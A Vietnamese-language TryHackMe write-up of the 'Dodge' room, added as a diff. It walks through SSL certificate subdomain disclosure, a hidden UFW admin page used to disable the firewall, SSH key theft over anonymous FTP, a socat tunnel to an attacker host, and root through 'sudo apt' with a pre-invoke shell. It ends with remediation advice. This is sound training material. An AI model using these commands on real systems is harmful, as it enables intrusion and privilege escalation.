@@ -1,0 +1,241 @@
+---
+title: 'Dodge: SSL Certificate Disclosure to UFW Firewall Bypass, SSH Key Theft, and sudo apt Root'
+description: 'Hướng dẫn giải phòng Dodge trên TryHackMe — chứng chỉ SSL lộ tên miền nội bộ, trang quản lý UFW ẩn cho phép mở cổng FTP và lấy khóa SSH, ứng dụng ghi chú nội bộ lộ thông tin đăng nhập, và sudo apt dẫn đến root.'
+date: 2026-11-28
+platform: tryhackme
+room: 'Dodge'
+roomUrl: 'https://tryhackme.com/room/dodge'
+difficulty: medium
+tags:
+  - 'web'
+  - 'ftp'
+  - 'linux'
+  - 'privesc'
+  - 'sudo'
+  - 'ssh'
+  - 'ssl'
+  - 'port-forwarding'
+vulnClasses:
+  - 'ssl certificate information disclosure'
+  - 'firewall misconfiguration'
+  - 'hardcoded credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Dodge" trên TryHackMe. Chứng chỉ SSL lộ các tên miền phụ nội bộ, một trong số đó ẩn chứa trang quản lý tường lửa UFW. Chúng ta dùng nó để mở khóa FTP, lấy khóa SSH dự phòng qua đăng nhập ẩn danh, chuyển hướng qua ứng dụng ghi chú nội bộ để đánh cắp thông tin đăng nhập của người dùng khác, và leo thang đặc quyền lên root thông qua lệnh apt được cấu hình sudo sai._
+
+> Flag, thông tin đăng nhập và khóa riêng đã được ẩn đi. Dodge là một thử thách huấn luyện được ủy quyền trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu thực hành hợp pháp. Các giá trị hiển thị dưới dạng `<redacted>` là thật trên máy nhưng được giấu ở đây.
+
+### Tóm tắt — toàn bộ chuỗi tấn công
+
+<Callout type="tldr">
+
+Nmap phát hiện cổng 22, 80, 443. **Chứng chỉ SSL trên cổng 443** lộ bảy tên miền phụ bao gồm `netops-dev.dodge.thm`. Tên miền phụ đó chứa một **biểu mẫu ẩn** và script `firewall.js` trỏ đến `firewall10110.php` — một **trang quản lý UFW**. Quy tắc tường lửa cho thấy **cổng 21 bị chặn**. Chúng ta mở khóa nó (hoặc tắt hoàn toàn UFW), kết nối qua **FTP ẩn danh**, và tải về **khóa SSH dự phòng** của người dùng `challenger`. Sau khi vào máy, chúng ta phát hiện **cổng 10000** đang lắng nghe cục bộ — một ứng dụng ghi chú nội bộ. Chúng ta chuyển tiếp cổng ra ngoài, tìm thấy **thông tin đăng nhập được mã hóa cứng** cho người dùng `cobra` trong mã nguồn trang đăng nhập (hoặc trực tiếp trong mã PHP của ứng dụng). `cobra` có thể chạy **`sudo /usr/bin/apt`** không cần mật khẩu → kỹ thuật GTFOBins → **root**.
+
+</Callout>
+
+### Mục tiêu
+
+```bash
+export IP=<target-ip>
+```
+
+Nmap cho thấy ba cổng mở — SSH (22), HTTP (80) và HTTPS (443), cả hai cổng web đều chạy Apache 2.4.41:
+
+```javascript
+22/tcp  open  ssh      OpenSSH 8.2p1 Ubuntu
+80/tcp  open  http     Apache httpd 2.4.41 (403 Forbidden)
+443/tcp open  ssl/http Apache httpd 2.4.41
+```
+
+Cổng 80 trả về 403 cho mọi thứ. Cổng 443 mới là nơi đáng chú ý — chứng chỉ SSL rất "nhiều chuyện".
+
+### Lỗ hổng: Lộ thông tin qua chứng chỉ SSL
+
+<Callout type="insight">
+
+Trường **Subject Alternative Name** của chứng chỉ TLS liệt kê bảy tên DNS:
+
+```javascript
+DNS:dodge.thm, DNS:www.dodge.thm, DNS:blog.dodge.thm,
+DNS:dev.dodge.thm, DNS:touch-me-not.dodge.thm,
+DNS:netops-dev.dodge.thm, DNS:ball.dodge.thm
+```
+
+Chứng chỉ SSL được thiết kế để công khai — bất kỳ ai hoàn thành TLS handshake đều nhìn thấy chúng. Việc liệt kê các tên miền phụ phát triển nội bộ trong chứng chỉ production tặng không kẻ tấn công một bản đồ trinh sát miễn phí về hạ tầng.
+
+</Callout>
+
+Chúng ta thêm cả bảy vào `/etc/hosts` và thăm dò từng tên miền trên cổng 80 và 443. Hầu hết trả về 403, nhưng hai tên miền phản hồi khác nhau trên cổng 443:
+
+- **`dev.dodge.thm`** — trang `phpinfo()` (hữu ích nhưng không phải điểm vào).
+- **`netops-dev.dodge.thm`** — trông có vẻ trống, nhưng mã nguồn kể một câu chuyện khác.
+
+### Bước 1 — phát hiện trang quản lý UFW ẩn
+
+Mã nguồn của `netops-dev.dodge.thm` chứa một biểu mẫu với `display:none` và thẻ script tải `firewall.js`. Script đó tham chiếu đến `firewall10110.php` — một trình quản lý tường lửa UFW trên web.
+
+Truy cập `https://netops-dev.dodge.thm/firewall10110.php` hiển thị giao diện chỉnh sửa quy tắc tường lửa đầy đủ. Các quy tắc hiện tại cho thấy:
+
+- Chính sách mặc định: **từ chối incoming**, cho phép outgoing.
+- **Cổng 21 (FTP) bị từ chối rõ ràng.**
+
+Giao diện chấp nhận lệnh theo định dạng `sudo ufw <command>`. Chúng ta mở FTP:
+
+```bash
+sudo ufw allow 21
+```
+
+Hoặc `sudo ufw disable` để tắt hoàn toàn tường lửa.
+
+### Bước 2 — FTP ẩn danh lộ khóa SSH dự phòng
+
+Sau khi mở khóa cổng 21, nmap xác nhận vsFTPd 3.0.3 với đăng nhập ẩn danh:
+
+```bash
+nmap -sC -sV -p 21 $IP
+# -> 21/tcp open  ftp  vsftpd 3.0.3
+# -> ftp-anon: Anonymous FTP login allowed
+```
+
+Chúng ta kết nối ẩn danh. Thư mục gốc FTP là thư mục home của người dùng chứa thư mục `.ssh`:
+
+```bash
+ftp -A $IP
+# -> 230 Login successful.
+ftp> ls -al
+# -> .ssh/      (directory)
+# -> user.txt   (no read permission)
+```
+
+Trong `.ssh`, chúng ta tìm thấy `authorized_keys` và `id_rsa_backup`:
+
+```bash
+ftp> cd .ssh
+ftp> get authorized_keys
+ftp> get id_rsa_backup
+```
+
+File `authorized_keys` tiết lộ tên người dùng:
+
+```javascript
+ssh-rsa AAAA... challenger@thm-lamp
+```
+
+### Bước 3 — SSH vào với tư cách challenger
+
+```bash
+chmod 400 id_rsa_backup
+ssh -i id_rsa_backup challenger@$IP
+```
+
+Chúng ta vào được với tư cách `challenger` và lấy flag người dùng:
+
+```bash
+cat ~/user.txt
+# -> THM{<redacted>}
+```
+
+### Bước 4 — chuyển hướng sang cobra qua ứng dụng ghi chú nội bộ
+
+Kiểm tra các dịch vụ nội bộ:
+
+```bash
+ss -tulpn
+# -> 127.0.0.1:10000  (listening locally)
+```
+
+Cấu hình vhost của Apache xác nhận một ứng dụng ghi chú được gắn vào `localhost:10000`:
+
+```bash
+apache2ctl -t -D DUMP_VHOSTS
+# -> 127.0.0.1:10000  localhost (/etc/apache2/sites-enabled/notes.conf:1)
+```
+
+Chúng ta chuyển tiếp cổng 10000 ra máy tấn công bằng socat. Trên máy tấn công:
+
+```bash
+socat TCP4-LISTEN:8844,bind=0.0.0.0,reuseaddr,fork TCP-LISTEN:4488,reuseaddr
+```
+
+Trên mục tiêu:
+
+```bash
+while true; do /tmp/socat TCP:$ATTACKER_IP:8844 TCP:127.0.0.1:10000; done
+```
+
+Ứng dụng ghi chú giờ có thể truy cập tại `http://127.0.0.1:4488`. Mã nguồn `login.php` chứa **thông tin đăng nhập trong comment HTML**. Sau khi đăng nhập, bảng điều khiển hiển thị thông tin đăng nhập SSH của cobra trong ghi chú "My SSH login".
+
+<Callout type="insight">
+
+**Lối tắt:** Với quyền truy cập hệ thống tệp với tư cách `challenger`, cùng thông tin đăng nhập có thể đọc trực tiếp từ mã nguồn ứng dụng tại `/var/www/notes/api/posts.php` — được mã hóa base64 trong biến PHP:
+
+```bash
+cat /var/www/notes/api/posts.php
+# -> $posts = 'W3si...In1d';
+echo '<base64-string>' | base64 -d
+# -> [{"title":"My SSH login","content":"cobra / <redacted>"}]
+```
+
+Chuyển tiếp cổng là hướng đi được dự định; đọc mã nguồn là lối tắt.
+
+</Callout>
+
+```bash
+su cobra
+# Password: <redacted>
+```
+
+### Bước 5 — sudo apt lên root
+
+```bash
+cobra@dodge:~$ sudo -l
+# -> (ALL) NOPASSWD: /usr/bin/apt
+```
+
+GTFOBins ghi nhận kỹ thuật leo thang đặc quyền qua hook pre-invoke của `apt`:
+
+```bash
+sudo /usr/bin/apt update -o APT::Update::Pre-Invoke::=/bin/sh
+# id
+# -> uid=0(root) gid=0(root) groups=0(root)
+cat /root/root.txt
+# -> THM{<redacted>}
+```
+
+### Tác động
+
+<Callout type="critical">
+
+**Cao — chuỗi tấn công nhiều giai đoạn dẫn đến chiếm quyền toàn bộ hệ thống:**
+
+- **Lộ thông tin qua chứng chỉ SSL** — phơi bày các tên miền phụ nội bộ không nên được công khai.
+- **Quản lý tường lửa không xác thực** — trang ẩn nhưng có thể truy cập cho phép bất kỳ ai chỉnh sửa quy tắc UFW.
+- **FTP ẩn danh với khóa SSH bị lộ** — khóa riêng SSH dự phòng có thể tải xuống mà không cần thông tin đăng nhập.
+- **Thông tin đăng nhập được mã hóa cứng trong mã nguồn** — mật khẩu SSH của người dùng khác được lưu dưới dạng văn bản thuần trong file PHP.
+- **Cấu hình sudo không an toàn** — `apt` với NOPASSWD cho phép leo thang đặc quyền dễ dàng lên root qua hook pre-invoke.
+
+</Callout>
+
+### Khuyến nghị khắc phục
+
+<Callout type="fix">
+
+1. **Loại bỏ tên miền nội bộ khỏi chứng chỉ production.** Sử dụng chứng chỉ riêng biệt cho dịch vụ nội bộ và bên ngoài, hoặc wildcard không liệt kê các host phát triển.
+2. **Xóa trang quản lý UFW** (hoặc ít nhất yêu cầu xác thực mạnh). Giao diện web chạy lệnh `sudo ufw` là một lỗ hổng bypass tường lửa chờ sẵn.
+3. **Tắt FTP ẩn danh** và không bao giờ lưu khóa riêng SSH trong thư mục FTP có thể truy cập. Xoay vòng cặp khóa đã bị lộ ngay lập tức.
+4. **Không bao giờ mã hóa cứng thông tin đăng nhập trong mã nguồn.** Sử dụng biến môi trường hoặc trình quản lý bí mật. Ứng dụng ghi chú lưu thông tin đăng nhập SSH trong biến PHP mã hóa base64 chỉ là lưu văn bản thuần với thêm một bước.
+5. **Hạn chế đặc quyền sudo.** `apt` với NOPASSWD là vector leo thang đã biết (GTFOBins). Nếu cần ủy quyền quản lý gói, sử dụng wrapper bị giới hạn chặn lệnh pre-invoke tùy ý.
+
+</Callout>
+
+### Bài học rút ra
+
+- **Chứng chỉ SSL là mỏ vàng trinh sát.** Luôn kiểm tra trường SAN — nó thường liệt kê các tên miền mà nhà phát triển quên rằng họ đã bao gồm.
+- **Biểu mẫu ẩn không phải bảo mật.** `display:none` chỉ giấu biểu mẫu khỏi người dùng thông thường, không phải bất kỳ ai đọc mã nguồn trang.
+- **Dịch vụ nội bộ cũng cần xác thực.** Ứng dụng ghi chú gắn vào [localhost](http://localhost/) có thể truy cập từ bất kỳ ai có shell trên máy. Nếu nó lưu thông tin đăng nhập, nó phải thực thi kiểm soát truy cập.
+- **sudo + trình quản lý gói = root.** `apt`, `pip`, `npm` và các công cụ tương tự có thể thực thi mã tùy ý theo thiết kế. Cho chúng NOPASSWD sudo tương đương với cho quyền root.
+
+Cảm ơn bạn đã đọc. Dodge là một chuỗi tấn công thỏa mãn, thưởng cho việc liệt kê cẩn thận ở mọi tầng — từ trường chứng chỉ đến quy tắc tường lửa đến dịch vụ nội bộ — và cho thấy cách mỗi lỗ hổng nhỏ kết hợp lại thành chiếm quyền toàn bộ.
